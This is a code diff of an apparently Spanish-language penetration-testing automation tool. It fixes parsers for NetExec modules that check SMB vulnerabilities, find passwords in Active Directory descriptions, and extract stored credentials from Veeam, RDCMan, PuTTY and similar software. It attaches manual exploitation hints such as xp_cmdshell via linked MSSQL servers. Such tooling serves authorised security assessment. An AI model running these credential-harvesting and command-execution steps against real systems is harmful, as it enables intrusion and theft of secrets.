@@ -5706,15 +5706,18 @@ def fp_smb(ip, ports, services, host, deep, base=None):
         # código fuente real de nxc (nxc/modules/ms17-010.py, smbghost.py, webdav.py — no adivinado):
         #   · ms17-010: "is likely VULNERABLE to MS17-010!" (vulnerable) / DoublePulsar infectado
         #     aparte: "Host is likely INFECTED with DoublePulsar!"; si no, "does NOT appear
-        #     vulnerable" o "Unable to detect" — ninguna de las dos comparte "VULNERABLE".
-        #   · smbghost: "Potentially vulnerable to SMBGhost (CVE-2020-0796)" si lo es; si no,
-        #     NO imprime nada (ni éxito ni fallo) — el check es un paquete SMB crudo por socket.
+        #     vulnerable" (no vulnerable) o "Unable to detect if this host is vulnerable" (NO
+        #     comprobado — ver _unchecked_finding).
+        #   · smbghost: "Potentially vulnerable to SMBGhost (CVE-2020-0796)" si lo es; si no es
+        #     vulnerable NO imprime nada; si no pudo conectar, "[-] Error while connecting to host"
+        #     (NO comprobado) — el check es un paquete SMB crudo por socket.
         #   · webdav: "WebClient Service enabled on: <host>" si el pipe 'DAV RPC Service' existe en
         #     IPC$ (indica el servicio WebClient activo) — vector de coacción NTLM alternativo al
         #     spooler/EFSR (ver fp_msrpc): fuerza al equipo a autenticarse por HTTP en vez de SMB.
         if not _is_samba(ports):
             rc, out17 = _run_capture_retry([nxc, "smb", ip, "-u", "", "-p", "", "-M", "ms17-010"], timeout=60)
             vuln17 = "VULNERABLE to MS17-010" in (out17 or "")
+            _unchecked_finding(res, "ms17-010", out17)
             # DoublePulsar poco fiable upstream: nxc construye esa línea con key.decode() sobre un int
             # (AttributeError), así que puede NO imprimirse o salir dentro de un traceback — se exige que
             # NO venga de un crash para no flipar el 'YA INFECTADO' por un error de nxc (#24).
@@ -5737,6 +5740,7 @@ def fp_smb(ip, ports, services, host, deep, base=None):
             # así que la salida vacía es un resultado VÁLIDO ("no vulnerable"), no un blip que reintentar.
             rc, outgh = run_capture([nxc, "smb", ip, "-u", "", "-p", "", "-M", "smbghost"], timeout=30)
             vulngh = "Potentially vulnerable to SMBGhost" in (outgh or "")
+            _unchecked_finding(res, "smbghost", outgh)
             _step(res, f"{nxc} smb {ip} -u '' -p '' -M smbghost", vulngh, outgh,
                   note="CVE-2020-0796 (SMBGhost): ¿dialecto SMB 3.1.1 con compresión activada? Comprobación de solo lectura, SIN credenciales")
             if vulngh:
@@ -5797,6 +5801,7 @@ def fp_smb(ip, ports, services, host, deep, base=None):
 
             rc, outwd = run_capture([nxc, "smb", ip, "-u", "", "-p", "", "-M", "webdav"], timeout=30)
             webdav_on = "WebClient Service enabled on" in (outwd or "")
+            _unchecked_finding(res, "webdav", outwd)
             _step(res, f"{nxc} smb {ip} -u '' -p '' -M webdav", webdav_on, outwd,
                   note="¿está el servicio WebClient (cliente WebDAV) activo? Vector de coacción NTLM alternativo "
                        "al spooler/EFSR: fuerza al equipo a autenticarse por HTTP en vez de SMB")
@@ -7026,15 +7031,15 @@ def fp_ldap(ip, ports, services, host, deep, base=None):
                 # "description" de las cuentas (fallo de higiene clásico en AD: alguien
                 # apunta ahí la contraseña inicial/temporal). Antes solo quedaba como
                 # sugerencia manual (con el nombre viejo del módulo, 'user-desc' — el
-                # actual en la wiki de nxc es 'get-desc-users'). Formato de salida SIN
-                # confirmar contra un run real (no hay ejemplo documentado en ningún
-                # sitio) — por eso, igual que el spider de contenido, se usa el MISMO
-                # regex genérico "esto podría ser una contraseña" sobre el output crudo
-                # en vez de intentar parsear campos exactos que podrían no coincidir.
+                # actual en la wiki de nxc es 'get-desc-users'). Formato de salida confirmado
+                # en el fuente (get-desc-users.py): "User: X description: Y" por usuario; el
+                # regex genérico "esto podría ser una contraseña" se aplica SOLO a la
+                # descripción (ver _desc_users_hits), no a la línea de login.
                 rc, out = run_capture([nxc, "ldap", ip, "-u", user, "-p", "", "-M", "get-desc-users"], timeout=60)
-                _step(res, f"{nxc} ldap {ip} -u '{user}' -p '' -M get-desc-users", rc == 0, out,
+                _desc_h = _desc_users_hits(out)
+                _step(res, f"{nxc} ldap {ip} -u '{user}' -p '' -M get-desc-users", bool(_desc_h), out,
                       note="busca contraseñas en el campo 'description' de las cuentas de usuario (fallo de higiene clásico en AD)")
-                if re.search(_SPIDER_SECRET_REGEX, out or "", re.I):
+                if _desc_h:
                     _ldesc_f = ("LDAP: la descripción de algún usuario podría contener una contraseña — "
                         "revisa la salida cruda del paso 'get-desc-users'")
                     res["findings"].append(("alta", _ldesc_f))
@@ -7407,21 +7412,18 @@ def fp_mssql(ip, ports, services, host, deep):
             logins = _parse_enum_logins(_mper["enum_logins"])
             if logins:
                 _mhit = True
-                sysadmins = [l for l, t, s in logins if "sysadmin" in (t + s).lower()]
+                # enum_logins solo da tipo (SQL User/Domain User/Windows Group…) y estado
+                # (ENABLED/DISABLED), NUNCA el rol: antes se buscaba 'sysadmin' en esos campos
+                # (código muerto, jamás casaba). Los roles se ven con enum_impersonate/mssql_priv.
                 res["findings"].append(("info",
                     f"MSSQL: {len(logins)} login(s) enumerado(s) — primeros: "
                     + ", ".join(l for l, _, _ in logins[:5]) + (" …" if len(logins) > 5 else "")))
-                if sysadmins:
-                    _sa_f = f"MSSQL: sysadmins visibles — {', '.join(sysadmins[:5])}"
-                    res["findings"].append(("alta", _sa_f))
-                    _attach_cmd(res, _sa_f, [
-                        f"impacket-mssqlclient {_m_auth}:''@{ip}   # -> EXECUTE AS LOGIN='{sysadmins[0]}'; SELECT IS_SRVROLEMEMBER('sysadmin')  "
-                        "# si puedes impersonar a un sysadmin → enable_xp_cmdshell → RCE"])
             links = _parse_enum_links(_mper["enum_links"])
             if links:
                 _mhit = True
                 _ml_txt = (f"MSSQL: linked server(s) — {', '.join(links[:5])} — pivot a otras instancias "
-                           "(EXECUTE AT; si el linked server corre como sysadmin, RCE directa)")
+                           "(EXECUTE AT; si el linked server corre como sysadmin, RCE directa; "
+                           "sp_linkedservers lista también la propia instancia: descártala)")
                 res["findings"].append(("alta", _ml_txt))
                 _attach_cmd(res, _ml_txt, [
                     f"impacket-mssqlclient {_m_auth}:''@{ip}   # luego: EXECUTE('xp_cmdshell ''whoami''') AT [{links[0]}]   # paso MANUAL (si el linked corre sysadmin)"])
@@ -7429,13 +7431,13 @@ def fp_mssql(ip, ports, services, host, deep):
             if imps:
                 _mhit = True
                 _mi_txt = (f"MSSQL: la cuenta '{_m_auth}' puede IMPERSONAR a {', '.join(imps[:5])} "
-                           "(EXECUTE AS LOGIN). Si alguno es sysadmin → RCE. Explotable con nxc -M mssql_priv o manual")
+                           "(EXECUTE AS LOGIN). Si alguno es sysadmin → RCE. Se confirma con nxc -M mssql_priv (ACTION=enum_priv) o a mano")
                 res["findings"].append(("alta", _mi_txt))
                 _attach_cmd(res, _mi_txt, [
-                    f"nxc mssql {ip} -u {shlex.quote(_m_auth)} -p '' -M mssql_priv -o IMPERSONATE={imps[0]}   # paso MANUAL: el módulo 'mssql_priv' ACTIVA xp_cmdshell e intenta ejecutar comandos — NUNCA se encadena solo"])
+                    f"nxc mssql {ip} -u {shlex.quote(_m_auth)} -p '' -M mssql_priv -o ACTION=enum_priv   # paso MANUAL: enum_priv (la acción por defecto) solo ENUMERA la ruta de impersonación/db_owner hasta sysadmin; ACTION=privesc SÍ intenta convertirte en sysadmin — NUNCA se encadena solo"])
             # Channel Binding: si NO está activo, los logins NTLM son relayables
-            cbt_lines = _nxc_payload_lines(_mper["mssql_cbt"])
-            if any("not enabled" in l.lower() or "disabled" in l.lower() for l in cbt_lines):
+            # (mssql_cbt solo existe en la rama de desarrollo de nxc; ver _parse_mssql_cbt)
+            if _parse_mssql_cbt(_mper["mssql_cbt"]) is True:
                 _mhit = True
                 res["findings"].append(("media",
                     "MSSQL: Channel Binding Token NO activo — autenticaciones NTLM relayables (NTLM relay to MSSQL)"))
@@ -14187,9 +14189,12 @@ def _nxc_split_by_module(out, module_names):
     return {n: "\n".join(lines) for n, lines in per_mod.items()}
 
 
-def _nxc_payload_lines(sub_out):
+def _nxc_payload_lines(sub_out, keep_marked=False):
     """Líneas payload (log.highlight = SIN marcador [+]/[-]/[*]) de una sub-salida ya troceada
-    por _nxc_split_by_module. Mismo patrón que _parse_lsassy/_parse_iis_appcmd. Puro."""
+    por _nxc_split_by_module. Mismo patrón que _parse_lsassy/_parse_iis_appcmd. Con
+    keep_marked=True se CONSERVAN también las que empiezan por '[' (los marcadores de nxc, o un
+    highlight que empieza por '[' como el de rdcman) — para los módulos que imprimen su dato con
+    log.display/log.success o con un '[' inicial. Puro."""
     payloads = []
     for raw in (sub_out or "").splitlines():
         line = raw.rstrip()
@@ -14197,7 +14202,7 @@ def _nxc_payload_lines(sub_out):
             continue
         m = _LSASSY_PREFIX_RE.match(line)
         payload = m.group(1) if m else line
-        if payload.startswith("["):   # banner [+]/[-]/[*]/[!] — nunca payload real
+        if payload.startswith("[") and not keep_marked:   # banner [+]/[-]/[*]/[!] — nunca payload real
             continue
         payloads.append(payload)
     return payloads
@@ -14228,24 +14233,30 @@ def _parse_reg_winlogon(out):
     for payload in _nxc_payload_lines(out):
         m = re.match(r"^(AutoAdminLogon|DefaultDomainName|DefaultUserName|DefaultPassword):\s*(.*)$", payload)
         if m:
-            data[m.group(1)] = m.group(2).strip()
+            # reg-winlogon imprime el REG_SZ tal cual, CON su terminador NUL (f'{reg_key}: {reg_value}',
+            # sin el .split("\x00") que sí hacen sus hermanos): sin quitarlo, 'P@ssw0rd\x00' lo
+            # descartaba _pool_add como "artefacto binario".
+            data[m.group(1)] = m.group(2).replace("\x00", "").strip()
     return data
 
 
 def _parse_eventlog_creds(out):
-    """context.log.highlight('Username: U') seguido de 'Password: P' por cada acierto
-    (regex sobre Event ID 4688/Sysmon) — confirmado en nxc/modules/eventlog_creds.py.
-    Devuelve [(username, password)]."""
-    users, pwds = [], []
+    """Por cada acierto eventlog_creds imprime (highlight) 'Credentials found! <línea>' y, SOLO si
+    su grupo de regex casó, 'Username: U' y/o 'Password: P' — confirmado en
+    nxc/modules/eventlog_creds.py (find_credentials: admite aciertos con solo contraseña de 6+
+    caracteres o solo usuario). Se agrupa por el marcador 'Credentials found!' y solo se devuelve
+    un par cuando el MISMO acierto trae usuario Y contraseña (antes un zip() de dos listas
+    independientes desplazaba todos los pares siguientes). Devuelve [(username, password)]."""
+    hits, cur = [], None
     for payload in _nxc_payload_lines(out):
-        m = re.match(r"^Username:\s*(.+)$", payload)
-        if m:
-            users.append(m.group(1).strip())
+        if payload.startswith("Credentials found!"):
+            cur = {}
+            hits.append(cur)
             continue
-        m = re.match(r"^Password:\s*(.+)$", payload)
-        if m:
-            pwds.append(m.group(1).strip())
-    return list(zip(users, pwds, strict=False))
+        m = re.match(r"^(Username|Password):\s*(.+)$", payload)
+        if m and cur is not None:
+            cur.setdefault(m.group(1), m.group(2).strip())
+    return [(h["Username"], h["Password"]) for h in hits if "Username" in h and "Password" in h]
 
 
 def _parse_powershell_history(out):
@@ -14256,65 +14267,71 @@ def _parse_powershell_history(out):
     cruda del paso)."""
     files_with_kw = []
     for payload in _nxc_payload_lines(out):
-        m = re.match(r"^(C:\\\S+)\s+\[\s+(.+?)\s+\]$", payload)
+        # La ruta lleva el nombre del perfil, que puede tener ESPACIOS ('C:\\Users\\John Doe\\…').
+        m = re.match(r"^(C:\\.+?)\s+\[\s+(.+?)\s+\]$", payload)
         if m:
             files_with_kw.append((m.group(1), m.group(2).strip().split()))
     return files_with_kw
 
 
 def _parse_veeam(out):
-    """context.log.highlight('{Description}: {UserName}:{Password}') — formato confirmado en
-    nxc/modules/veeam.py (bloque de highlight al final de dump_v11/dump_v12). Devuelve
-    [(usuario, secreto, descripción)]; cuando hay base-64 encoded sin descifrar queda
-    reflejado en la 'descripción'."""
+    """printCreds() de nxc/modules/veeam.py (v1.5.1): una TABLA con log.highlight —
+    cabecera f"{'Username':<40} {'Password':<40} {'Description'}", separador de guiones y una
+    fila f"{user:<40} {password:<40} {description}" por cuenta (el propio módulo colapsa los
+    espacios antes, así que usuario y contraseña son un solo token cada uno). Devuelve
+    [(usuario, secreto, descripción)] (descripción vacía si falta)."""
     creds = []
     for payload in _nxc_payload_lines(out):
-        # Tolerante a espacios/colons extra ANTES del par user:pass ('Description: user:pass',
-        # 'Description :: user:pass', 'Description:user:pass') — pero el colon INTERNO que
-        # separa user de pass debe ir pegado a ambos lados (sin espacios), que es justo el
-        # formato real del f-string de nxc ('{UserName}:{Password}', sin espacio alguno).
-        m = re.match(r"^(.+?)[:\s]+(\S+?):(\S+)$", payload)
-        if m:
-            creds.append((m.group(2).strip(), m.group(3).strip(), m.group(1).strip()))
+        parts = payload.split(None, 2)
+        if len(parts) < 2:
+            continue
+        if parts[0] == "Username" and parts[1] == "Password":
+            continue   # cabecera
+        if set(parts[0]) <= set("-"):
+            continue   # separador '--------  --------  -----------'
+        creds.append((parts[0], parts[1], parts[2].strip() if len(parts) > 2 else ""))
     return creds
+
+
+# handle_confCons_file de nxc/modules/mremoteng.py: log.highlight(f"{name}:{host} - {domain}\\{username}:{password}")
+# con host = f" {protocol}://{hostname}:{port}" (o " " si no hay hostname) y domain = el dominio, o el
+# hostname si el dominio está vacío.
+_MREMOTENG_RE = re.compile(
+    r"^(.*?):\s*(?:\w+://(?P<host>\S+?):\d+)?\s+-\s+(?P<dom>[^\\]*)\\(?P<user>[^:]*):(?P<pw>.*)$")
 
 
 def _parse_mremoteng(out):
-    """mremoteng imprime con log.success/log.info — confirmado en nxc/modules/mremoteng.py:
-    tras 'Found confCons.xml file' va una línea 'User:/Password:/Host:' por entrada. Devuelve
-    [(user, password, host)]."""
+    """mremoteng imprime UNA línea highlight por conexión con contraseña
+    (f"{name}:{host} - {domain}\\{username}:{password}", mremoteng.py v1.5.1) — confirmado en el
+    fuente del módulo. Devuelve [(user, password, host)] con el usuario SIN dominio (host vacío
+    si la conexión no tiene hostname)."""
     creds = []
-    user = pwd = host = None
     for payload in _nxc_payload_lines(out):
-        m = re.match(r"^Username:\s*(.+)$", payload); user = m.group(1).strip() if m else user
-        m = re.match(r"^Password:\s*(.+)$", payload); pwd = m.group(1).strip() if m else pwd
-        m = re.match(r"^(?:Host|Hostname):\s*(.+)$", payload); host = m.group(1).strip() if m else host
-        if user and pwd:
-            creds.append((user, pwd, host or ""))
-            user = pwd = host = None
+        m = _MREMOTENG_RE.match(payload)
+        if m and m.group("user") and m.group("pw"):
+            creds.append((m.group("user"), m.group("pw"), m.group("host") or ""))
     return creds
 
 
+# rdcman.py (v1.5.1): log.highlight(f"[{winuser}][{profile_name}] {server_name} - {user}:{pass}") para un
+# perfil de SERVIDOR, o f"[{winuser}][{profile_name}] {user}:{pass}" para el resto — empieza por '[',
+# así que _nxc_payload_lines las descarta como banner salvo con keep_marked=True.
+_RDCMAN_RE = re.compile(r"^\[[^\]]*\]\[[^\]]*\]\s+(?:(?P<server>[^:]+?) - )?(?P<user>[^:\s][^:]*):(?P<pw>.*)$")
+
+
 def _parse_rdcman(out):
-    """BUG real (confirmado por inconsistencia + ausencia total de test): la versión anterior
-    asumía 'profileName=P server=S username=U password=P' los TRES campos en una sola línea —
-    pero rdcman.py es, como mremoteng/winscp/putty (sus 3 hermanos dploot, todos con el MISMO
-    patrón confirmado y con fixture real en --selftest), un módulo que imprime con
-    context.log.highlight() UNA LÍNEA POR CAMPO ('Server:' / 'Username:' / 'Password:'), no
-    los tres juntos. Con el formato real multi-línea, la versión anterior nunca encontraba los
-    3 campos en la MISMA línea → devolvía [] siempre, perdiendo en silencio una credencial RDP
-    guardada marcada como hallazgo crítico. Ningún test (ni siquiera sintético) lo cubría, a
-    diferencia de sus hermanos — la misma señal que delató _parse_badpwd_from_users esta
-    sesión. Devuelve [(user, password, server)]."""
+    """rdcman imprime una línea por credencial: '[winuser][perfil] servidor - usuario:contraseña'
+    (confirmado en nxc/modules/rdcman.py v1.5.1; sin 'servidor - ' si el perfil no es de
+    servidor). El módulo NO imprime 'Server:/Username:/Password:' — ese formato era inventado.
+    Devuelve [(user, password, server)] sin duplicados, con el usuario sin 'DOMINIO\\'."""
     creds = []
-    user = pwd = server = None
-    for payload in _nxc_payload_lines(out):
-        m = re.match(r"^(?:Server|Host|Hostname):\s*(.+)$", payload, re.I); server = m.group(1).strip() if m else server
-        m = re.match(r"^(?:User|Username):\s*(.+)$", payload, re.I); user = m.group(1).strip() if m else user
-        m = re.match(r"^Password:\s*(.+)$", payload, re.I); pwd = m.group(1).strip() if m else pwd
-        if user and pwd:
-            creds.append((user, pwd, server or ""))
-            user = pwd = server = None
+    for payload in _nxc_payload_lines(out, keep_marked=True):
+        m = _RDCMAN_RE.match(payload)
+        if not m or not m.group("pw"):
+            continue
+        item = (re.split(r"[\\/]", m.group("user").strip())[-1], m.group("pw"), (m.group("server") or "").strip())
+        if item not in creds:
+            creds.append(item)
     return creds
 
 
@@ -14338,20 +14355,48 @@ def _parse_winscp(out):
     return creds
 
 
+def _putty_blocks(out):
+    """Bloques de sesión de putty.extract_session() (nxc v1.5.1): tras '[+] Private key found for
+    user …' (clave descargada) o '[+] Found proxy credentials for user …' (credenciales de proxy)
+    van, uno por highlight, 'Sessionname:', 'Host: H:port', 'Protocol:' y — solo en el bloque de
+    proxy — 'Proxy Host:', 'Proxy Username:', 'Proxy Password:'. Devuelve una lista de dicts con
+    'kind' ('key'|'proxy'). Puro."""
+    blocks, cur, kind = [], None, None
+    for payload in _nxc_payload_lines(out, keep_marked=True):
+        if payload.startswith("[+] Private key found"):
+            kind = "key"
+            continue
+        if payload.startswith("[+] Found proxy credentials"):
+            kind = "proxy"
+            continue
+        m = re.match(r"^(Sessionname|Host|Protocol|Proxy Host|Proxy Username|Proxy Password):\s*(.*)$", payload)
+        if not m or kind is None:
+            continue
+        if m.group(1) == "Sessionname":
+            cur = {"kind": kind}
+            blocks.append(cur)
+        if cur is not None:
+            cur[m.group(1)] = m.group(2).strip()
+    return blocks
+
+
 def _parse_putty_sessions(out):
-    """putty imprime (tras 'Private key found for user'): 'Sessionname: S' / 'Host: H:port' /
-    'Protocol: P' — confirmado en nxc/modules/putty.py. Devuelve [(session, host, protocol)].
-    El propio módulo descarga la clave privada a tu máquina (nxc_path/modules/putty)."""
-    sessions = []
-    name = host = proto = None
-    for payload in _nxc_payload_lines(out):
-        m = re.match(r"^Sessionname:\s*(.+)$", payload); name = m.group(1).strip() if m else name
-        m = re.match(r"^Host:\s*(.+)$", payload); host = m.group(1).strip() if m else host
-        m = re.match(r"^Protocol:\s*(.+)$", payload); proto = m.group(1).strip() if m else proto
-        if name and host:
-            sessions.append((name, host, proto or "ssh"))
-            name = host = proto = None
-    return sessions
+    """Sesiones PuTTY con CLAVE PRIVADA ('[+] Private key found for user …' seguido de
+    'Sessionname: S' / 'Host: H:port' / 'Protocol: P') — confirmado en nxc/modules/putty.py.
+    Devuelve [(session, host, protocol)]. El módulo descarga la clave a tu máquina
+    (nxc_path/modules/PuTTY). Los bloques 'Found proxy credentials' NO son una clave: van aparte
+    en _parse_putty_proxy."""
+    return [(b["Sessionname"], b["Host"], b.get("Protocol") or "ssh")
+            for b in _putty_blocks(out) if b["kind"] == "key" and b.get("Sessionname") and b.get("Host")]
+
+
+def _parse_putty_proxy(out):
+    """Credenciales de PROXY guardadas en PuTTY ('[+] Found proxy credentials for user …' +
+    'Proxy Host:' / 'Proxy Username:' / 'Proxy Password:'). Devuelve
+    [(session, proxy_host, proxy_user, proxy_password)]."""
+    return [(b.get("Sessionname", ""), b.get("Proxy Host", ""), b["Proxy Username"], b["Proxy Password"])
+            for b in _putty_blocks(out)
+            if b["kind"] == "proxy" and b.get("Proxy Username") and b.get("Proxy Password")]
 
 
 def _parse_keepass_discover(out):
@@ -15124,13 +15169,13 @@ def _run_privesc_distill(path, builder, label):
 
 
 def _parse_ntlmv1(out):
-    """nxc/modules/ntlmv1.py: 'The host supports NTLMv1' (vulnerable) / '... supports NTLMv2 only'.
-    Devuelve True/False/None."""
+    """nxc/modules/ntlmv1.py (v1.5.1): SOLO imprime algo cuando NTLMv1 está permitido —
+    log.highlight("NTLMv1 allowed on: {host} - LmCompatibilityLevel = {0|1|2}"). Con nivel >= 3 (o
+    sin la clave) no imprime NADA, así que la ausencia de línea no prueba nada. Devuelve True si
+    está permitido, None si no hay dato (nunca False: ese caso no existe en la salida)."""
     for payload in _nxc_payload_lines(out):
-        if "NTLMv1" in payload and "support" in payload.lower():
+        if re.match(r"^NTLMv1 allowed on: .+ - LmCompatibilityLevel = \d", payload):
             return True
-        if "NTLMv2" in payload and "support" in payload.lower():
-            return False
     return None
 
 
@@ -15190,15 +15235,30 @@ def _parse_msol(out):
 
 # ── Parsers LDAP enum ──
 def _parse_dump_computers(out):
-    """nxc/modules/dump-computers.py: por cada equipo, highlight 'name   ip   os' (tabulado).
-    Devuelve [(hostname, ip_o_vacio, os_o_vacio)]."""
+    """nxc/modules/dump-computers.py (v1.5.1): tras '[+] Found the following computers:', una
+    highlight por equipo f"{dNSHostName} ({operatingSystem})" (con TYPE=fqdn/netbios, solo el
+    nombre). NO imprime la IP. Devuelve [(hostname, '', os_o_vacio)] (el campo IP queda vacío)."""
     comps = []
     for payload in _nxc_payload_lines(out):
-        # Entradas tipo: 'DC01.htb.local  192.168.1.10  Windows Server 2022'
-        parts = payload.split()
-        if len(parts) >= 1 and "." in parts[0]:
-            comps.append((parts[0], parts[1] if len(parts) > 1 else "", " ".join(parts[2:]) if len(parts) > 2 else ""))
+        m = re.match(r"^(\S+)(?:\s+\((.*)\))?$", payload.strip())
+        if m and "." in m.group(1):
+            comps.append((m.group(1), "", (m.group(2) or "").strip()))
     return comps
+
+
+def _desc_users_hits(out):
+    """Usuarios de `nxc ldap -M get-desc-users` cuya DESCRIPCIÓN parece una contraseña. El módulo
+    (v1.5.1) imprime por usuario, con highlight, f"User: {sAMAccountName} description: {desc}".
+    El regex de 'parece secreto' (_SPIDER_SECRET_REGEX) se aplica SOLO a la descripción: sobre la
+    salida cruda casaba con la línea de login '[+] dom\\user:Password123!' y daba un hallazgo
+    falso aunque ninguna descripción tuviera nada. Devuelve [(user, description)]. Puro."""
+    per = _nxc_split_by_module(out or "", ("get-desc-users",))["get-desc-users"]
+    hits = []
+    for payload in _nxc_payload_lines(per):
+        m = re.match(r"^User:\s*(.+?)\s+description:\s*(.*)$", payload)
+        if m and re.search(_SPIDER_SECRET_REGEX, m.group(2), re.I):
+            hits.append((m.group(1), m.group(2).strip()))
+    return hits
 
 
 def _parse_get_info_users(out):
@@ -15256,14 +15316,45 @@ def _parse_gpp_privileges(out):
     return privs
 
 
+_GPP_DANGEROUS_PRIVS = frozenset({
+    "SeImpersonatePrivilege", "SeAssignPrimaryTokenPrivilege", "SeBackupPrivilege",
+    "SeRestorePrivilege", "SeDebugPrivilege", "SeLoadDriverPrivilege", "SeTcbPrivilege",
+    "SeTakeOwnershipPrivilege", "SeCreateTokenPrivilege"})
+
+
+def _gpp_priv_findings(res, u, out, seen):
+    """Hallazgos de 'nxc smb -M gpp_privileges' (privilegios que asignan los GPO, con los SIDs ya
+    resueltos). Devuelve True si el módulo dio algún privilegio. Testeable sin red."""
+    hit = False
+    for priv, trustees in _parse_gpp_privileges(out):
+        hit = True
+        _add_once(res, "alta" if priv in _GPP_DANGEROUS_PRIVS else "info",
+                  f"SMB (cred {u}): GPO asigna '{priv}' a {', '.join(trustees[:5])}"
+                  + (" …" if len(trustees) > 5 else ""),
+                  f"gpp_priv {priv}", seen)
+    return hit
+
+
 # ── Parsers MSSQL ──
+_ENUM_LOGINS_ROW_RE = re.compile(
+    r"^(?P<name>.+?)\s+(?P<type>SQL User|Domain User|Local User|Windows Group|Certificate Login|"
+    r"Asymmetric Key Login)\s+(?P<status>ENABLED|DISABLED)$")
+
+
 def _parse_enum_logins(out):
-    """nxc/modules/enum_logins.py: tabla 'Login Name | Type | Status' tras highlight con
-    cabecera; cada fila una highlight. Devuelve [(login, type, status)], descartando cabecera
-    y separadores."""
+    """nxc/modules/enum_logins.py (v1.5.1): cabecera f"{'Login Name':<35} {'Type':<15} {'Status'}",
+    separador y una fila f"{login_name:<35} {login_type:<15} {status}" por login. Tipo ∈ {SQL User,
+    Domain User, Local User, Windows Group, Certificate Login, Asymmetric Key Login, o type_desc};
+    estado ∈ {ENABLED, DISABLED}. OJO: 'Certificate Login'/'Asymmetric Key Login' desbordan la
+    columna de 15 → solo UN espacio antes del estado (un split por 2+ espacios perdía la fila).
+    NO informa de roles (sysadmin…). Devuelve [(login, type, status)]."""
     rows = []
     for payload in _nxc_payload_lines(out):
         if payload.startswith("Login Name") or set(payload) <= set("- "):
+            continue
+        m = _ENUM_LOGINS_ROW_RE.match(payload.strip())
+        if m:
+            rows.append((m.group("name"), m.group("type"), m.group("status")))
             continue
         parts = re.split(r"\s{2,}", payload.strip())
         if len(parts) >= 3:
@@ -15271,23 +15362,56 @@ def _parse_enum_logins(out):
     return rows
 
 
+def _nxc_display_items(out, header):
+    """Elementos de una lista que un módulo imprime como log.success(header) seguido de una
+    log.display(f"  - {item}") por elemento (salen como '[*]   - item', que _nxc_payload_lines
+    descarta como banner). Solo cuenta lo que va DESPUÉS de la cabecera de éxito. Puro."""
+    items, on = [], False
+    for payload in _nxc_payload_lines(out, keep_marked=True):
+        if payload.startswith("[+]") and header in payload:
+            on = True
+            continue
+        m = re.match(r"^\[\*\]\s+-\s+(.+)$", payload)
+        if on and m:
+            items.append(m.group(1).strip())
+    return items
+
+
 def _parse_enum_impersonate(out):
-    """nxc/modules/enum_impersonate.py: tras '[+] Users with impersonation rights:', una
-    highlight por login impersonable. Devuelve lista de logins."""
-    users = []
-    for payload in _nxc_payload_lines(out):
-        if payload and not payload.startswith("Users with"):
-            users.append(payload.strip())
-    return users
+    """nxc/modules/enum_impersonate.py (v1.5.1): log.success('Users with impersonation rights:') y
+    por login log.display(f'  - {user}') → '[*]   - user'. Sin ninguno: log.fail('No users with
+    impersonation rights found.'). Devuelve la lista de logins."""
+    return _nxc_display_items(out, "Users with impersonation rights")
 
 
 def _parse_enum_links(out):
-    """nxc/modules/enum_links.py: tras '[+] Linked servers found:', una highlight por servidor."""
+    """nxc/modules/enum_links.py (v1.5.1): log.success('Linked servers found:') y por servidor
+    log.display(f'  - {server}') ('[*]   - srv'); con admin además, por servidor enlazado,
+    'Linked server: X' / '  - Local login: …' / '  - Remote login: …' (log.display). OJO:
+    sp_linkedservers lista también la PROPIA instancia. Devuelve los nombres de servidor."""
     servers = []
-    for payload in _nxc_payload_lines(out):
-        if payload and not payload.startswith("Linked servers"):
-            servers.append(payload.strip())
+    for it in _nxc_display_items(out, "Linked servers found"):
+        if not re.match(r"^(?:Local|Remote) login:", it):
+            servers.append(it)
+    for payload in _nxc_payload_lines(out, keep_marked=True):
+        m = re.match(r"^\[\*\]\s+Linked server:\s+(.+)$", payload)
+        if m and m.group(1).strip() not in servers:
+            servers.append(m.group(1).strip())
     return servers
+
+
+def _parse_mssql_cbt(out):
+    """nxc/modules/mssql_cbt.py (SOLO en la rama de desarrollo; no está en v1.5.1): highlight
+    'TLS not required: Channel Binding Token NOT REQUIRED' / 'Connection successful: Channel
+    Binding Token NOT REQUIRED' (→ relayable), 'Connection failed: Channel Binding Token
+    REQUIRED' (→ protegido) o 'Local auth: CANNOT check Channel Binding Token configuration'.
+    Devuelve True (NO exigido), False (exigido) o None (no se pudo comprobar / sin salida)."""
+    for payload in _nxc_payload_lines(out):
+        if "Channel Binding Token NOT REQUIRED" in payload:
+            return True
+        if "Channel Binding Token REQUIRED" in payload:
+            return False
+    return None
 
 
 # ── Parsers SMB anonymous ──
@@ -15310,10 +15434,42 @@ def _parse_ioxidresolver(out):
     """nxc/modules/ioxidresolver.py: 'Address: X.X.X.X' por cada interfaz adicional detectada."""
     addrs = []
     for payload in _nxc_payload_lines(out):
-        m = re.match(r"^Address:\s*(\S+)$", payload)
+        # El módulo imprime f"Address: {NetworkAddr}" con el NUL final del NDR (él mismo usa
+        # NetworkAddr[:-1]): sin quitarlo, 'a != ip' no filtraba la IP del propio host.
+        m = re.match(r"^Address:\s*(\S+)$", payload.replace("\x00", ""))
         if m:
             addrs.append(m.group(1))
     return addrs
+
+
+# Mensajes con los que ms17-010 / smbghost / webdav dicen que NO PUDIERON comprobar (todos log.fail,
+# '[-]'). Ausencia de "VULNERABLE" no es "no vulnerable" en estos casos.
+_NXC_UNCHECKED_RES = {
+    "ms17-010": re.compile(r"Unable to detect if this host is vulnerable"),
+    "smbghost": re.compile(r"Error while connecting to host: ?(.*)"),
+    "webdav": re.compile(r"Error enumerating WebDAV: ?(.*)"),
+}
+
+
+def _nxc_unchecked(mod, out):
+    """Texto del mensaje con que el módulo `mod` (ms17-010 | smbghost | webdav) dice que no pudo
+    hacer la comprobación, o None. Confirmado en el fuente de nxc v1.5.1: ms17-010.py
+    ('<ip> Unable to detect if this host is vulnerable'), smbghost.py ('Error while connecting to
+    host: <e>') y webdav.py ('Error enumerating WebDAV: <STATUS_…>'). Puro."""
+    m = _NXC_UNCHECKED_RES[mod].search(out or "")
+    return m.group(0).strip() if m else None
+
+
+def _unchecked_finding(res, mod, out, prefix="SMB"):
+    """Si `mod` no pudo comprobar, deja un hallazgo 'info' que lo diga (en vez de callar, que se
+    lee como 'no vulnerable'). Devuelve True si lo añadió."""
+    msg = _nxc_unchecked(mod, out)
+    if not msg:
+        return False
+    res["findings"].append(("info",
+        f"{prefix}: {mod} NO CONCLUYENTE — nxc dijo «{msg}»: no se pudo comprobar, "
+        "que no salga vulnerable aquí NO significa que no lo sea (repite con credencial o comprueba a mano)"))
+    return True
 
 
 def _dump_sam(res, base_cmd, shown_base, ip, p, pool):
@@ -15481,7 +15637,7 @@ def _dump_iis(res, base_cmd, shown_base, ip, p, pool):
